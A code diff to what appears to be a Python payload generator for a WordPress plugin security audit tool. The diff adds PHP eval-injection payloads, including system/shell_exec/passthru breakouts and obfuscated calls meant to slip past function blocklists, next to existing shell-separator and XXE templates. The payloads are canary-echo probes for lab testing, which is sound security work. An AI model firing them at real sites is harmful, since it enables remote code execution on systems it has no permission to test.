@@ -21,15 +21,15 @@ import urllib.parse
 
 # Default run budget for tactics (spec #11): the CLI exposes this as
 # --tactics N / --tactics max and a `tactics_budget` settings key.
-# 50,000 sits in the middle of the 10,000–132,125 range.
+# 50,000 sits in the middle of the 10,000–181,731 range.
 DEFAULT_TACTICS_BUDGET = 50000
 
 # Tactic counts are a RANGE, not a cap: the engine supports
-# 10,000–132,125 tactics (the true total of the tactic space:
-# 72 templates x 12 operators, single/pair/triple chains).
+# 10,000–181,731 tactics (the true total of the tactic space:
+# 84 templates x 12 operators, single/pair/triple chains).
 # There is no hard cap at 10k anywhere in this module.
 MIN_TACTICS_RANGE = 10000
-MAX_TACTICS_RANGE = 132125
+MAX_TACTICS_RANGE = 181731
 
 # ---------------------------------------------------------------------------
 # Base tactics: bug class -> list of payload templates.
@@ -112,12 +112,40 @@ BASE_TACTICS = {
         "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % pe SYSTEM \"http://127.0.0.1:9/{value}\"> %pe;]><r/>",
     ],
     # CWE-78: OS command injection (lab-only, harmless commands).
+    # CWE-94 / CWE-95: remote code execution. The first five are OS
+    # shell separators ({value} is the command, "id" by default). The
+    # rest are PHP code-injection payloads for eval() /
+    # create_function() / assert() sinks: the sink executes the input
+    # as PHP code, so the payload IS PHP -- break out of the
+    # surrounding string (or run in direct code context) and echo the
+    # RCE canary. Every PHP template carries WP-AUDIT-CANARY-RCE
+    # verbatim: marker_for_tactic (binder.py) looks for that canary
+    # in the payload, so the probe's marker check keys on it.
+    # PHP function names are case-insensitive, so case_flip mutants
+    # stay valid -- that is what defeats naive function blocklists.
+    # The assert() template is legacy only: PHP 8 no longer evaluates
+    # assert() strings, so it fires on PHP 7 labs at most.
     "rce": [
         "; {value}",
         "| {value}",
         "&& {value}",
         "`{value}`",
         "{param}={value};echo WP-AUDIT-CANARY-RCE",
+        # --- PHP eval payloads: single-quote breakout ---
+        "'; echo WP-AUDIT-CANARY-RCE; //",
+        "'; system('echo WP-AUDIT-CANARY-RCE'); //",
+        "'; echo shell_exec('echo WP-AUDIT-CANARY-RCE'); //",
+        "'; passthru('echo WP-AUDIT-CANARY-RCE'); //",
+        "'; $f='system'; $f('echo WP-AUDIT-CANARY-RCE'); //",
+        "'; ('sys'.'tem')('echo WP-AUDIT-CANARY-RCE'); //",
+        "'; echo `echo WP-AUDIT-CANARY-RCE`; //",
+        "'; assert('echo WP-AUDIT-CANARY-RCE'); //",
+        # --- PHP eval payloads: double-quote breakout ---
+        '"; echo WP-AUDIT-CANARY-RCE; //',
+        '"; system(\'echo WP-AUDIT-CANARY-RCE\'); //',
+        # --- PHP eval payloads: direct code context ---
+        "echo 'WP-AUDIT-CANARY-RCE';",
+        "system('echo WP-AUDIT-CANARY-RCE');",
     ],
     # CWE-601: open redirect.
     "open-redirect": [
@@ -405,7 +433,7 @@ def _variants_for_template(template, param, base_value):
                     add(variant, [name1, name2])
     # Ordered triples: op1 then op2 then op3 (spec #11 scale — the
     # depth-3 chains are what lift the library from ~13k to the
-    # 10,000–132,125 tactic range; they stream last by score, so a
+    # 10,000–181,731 tactic range; they stream last by score, so a
     # small budget never pays the noise cost of deep chains).
     for name1 in PAIR_OPERATORS:
         func1 = MUTATION_OPERATORS[name1]
@@ -429,7 +457,7 @@ def generate_tactics(bug_class, base_value=None, limit=None,
     hash across templates of the same run). Generator-based: tens of
     thousands of tactics without holding them all in memory.
     ``limit`` caps the total number yielded (None = no cap — there is
-    NO hard cap at 10k; the supported range is 10,000–132,125).
+    NO hard cap at 10k; the supported range is 10,000–181,731).
     ``plugin_type`` / ``history`` feed score_tactic() so scores match
     the audit being run. Raises ValueError for an unknown bug class.
     """
@@ -734,7 +762,7 @@ def generate_stream(bug_classes, budget=None, plugin_type="general",
 
     ``bug_classes``: one class, "all", or a list of classes.
     ``budget``: max tactics to yield (None = DEFAULT_TACTICS_BUDGET
-    = 50000; the supported range is 10,000–132,125 — no hard cap at
+    = 50000; the supported range is 10,000–181,731 — no hard cap at
     10k, and a budget above the available total simply exhausts the
     library). Ordering by score works without materialising because a
     tactic's score depends only on its bug class: classes are visited
